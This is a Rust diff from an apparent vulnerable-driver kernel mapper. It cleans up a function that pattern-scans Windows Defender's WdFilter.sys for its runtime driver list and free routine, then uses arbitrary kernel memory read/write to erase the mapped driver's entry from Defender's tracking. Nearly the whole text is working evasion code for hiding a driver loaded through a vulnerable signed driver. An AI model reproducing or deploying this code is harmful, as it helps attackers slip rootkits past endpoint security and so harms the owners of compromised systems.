@@ -20,16 +20,13 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
         };
         let windows_dir = std::env::var("WINDIR").unwrap_or_else(|_| r"C:\Windows".to_string());
         let path = wdfilter.fullpath.replace(r"\SystemRoot", &windows_dir);
-        let runt_driver_lists_addr = self.search_pattern(&[pattern], "WdFilter.sys", &path, "PAGE")?
-            .ok_or(MapErr::RuntimeDriversListNotFound)?;
+        let runt_driver_lists_addr = self.search_pattern(&[pattern], "WdFilter.sys", &path, "PAGE")?.ok_or(MapErr::RuntimeDriversListNotFound)?;
 
         let pattern = PatternSearch {
             pattern: vec![Some(0xff), Some(0x05), None, None, None, None, Some(0x48), Some(0x39), Some(0x11)],
             offset: 0
         };
-        let runt_drivers_count_addr = self.search_pattern(&[pattern], "WdFilter.sys", &path, "PAGE")?
-            .ok_or(MapErr::RuntimeDriversCountNotFound)?;
-
+        let runt_drivers_count_addr = self.search_pattern(&[pattern], "WdFilter.sys", &path, "PAGE")?.ok_or(MapErr::RuntimeDriversCountNotFound)?;
 
         let pattern = [
             PatternSearch {
@@ -37,28 +34,8 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
                 offset: 3,
             },
             PatternSearch {
-                pattern: vec![
-                    Some(0x89),
-                    None,
-                    Some(0x08),
-                    None,
-                    None,
-                    None,
-                    Some(0xE8),
-                    None,
-                    None,
-                    None,
-                    None,
-                    None,
-                    None,
-                    None,
-                    None,
-                    None,
-                    None,
-                    None,
-                    Some(0xE9),
-                ],
-                offset: 6
+                pattern: vec![Some(0x89), None, Some(0x08), None, None, None, Some(0xE8), None, None, None, None, None, None, None, None, None, None, None, Some(0xE9)],
+                offset: 6,
             }
         ];
         let free_driver_info_ex_addr = self.search_pattern(&pattern, "WdFilter.sys", &path, "PAGE")?.ok_or(MapErr::FreeDriversInfoExNotFound)?;
@@ -71,24 +48,20 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
         let free_drv_info_ex = self.read_and_resolve_rel_addr(VirtAddr::new(free_driver_info_ex_addr), 64, Some(4))?.ok_or(MapErr::ResolveFreeDriverInfoEx)?;
         let mut entry = self.read_memory_t::<u64>(runt_driver_list_head)?;
         while entry != runt_driver_list_head {
-            println!("[DEBUG] entry = {:#x}", entry);
             if let Ok(unicode) = self.read_memory_t::<UNICODE_STRING>(entry + 0x10) {
                 let mut buffer = vec![0u8; unicode.Length as usize];
                 self.vuln_read_memory(VirtAddr::new(unicode.Buffer as u64), &mut buffer)?;
                 let utf16: Vec<u16> = buffer.chunks_exact(2).map(|chunk| u16::from_le_bytes([chunk[0], chunk[1]])).collect();
                 let un_name = String::from_utf16_lossy(&utf16);
                 let file_name = Path::new(&self.driver_path).file_name().unwrap().to_string_lossy().to_string();
-                println!("[DEBUG] un name = {un_name} - {file_name}");
                 if un_name.contains(&file_name) {
                     let mut removed = false;
                     let same_idx_list = entry - 0x10;
                     for i in 0..256 {
                         let addr = runt_driver_array + (i * 8);
                         let drv = self.read_memory_t::<u64>(addr)?;
-                        println!("[DEBUG] drv & same idx list = {:#x} - {:#x}", drv, same_idx_list);
                         if drv == same_idx_list {
                             let emptyval = runt_driver_count + 1;
-                            println!("[DEBUG] empty val = {emptyval}");
                             self.write_memory_t(addr, emptyval)?;
                             removed = true;
                         }
@@ -110,12 +83,12 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
                     if magic != 0xDA18 {
                         return Err(MapErr::InvalidMagicDriverData)
                     }
-                    self.call_custom_handler(VirtAddr::new(free_drv_info_ex), driver_info, 0, 0, 0)?;
+                    self.call_custom_handler(VirtAddr::new(free_drv_info_ex), driver_info, 0, 0)?;
+                    return Ok(());
                 }
             }
             entry = self.read_memory_t(entry + offset_of!(LIST_ENTRY, Flink) as u64)?;
         }
-        println!("=======================================\n");
         Ok(())
     }
 }
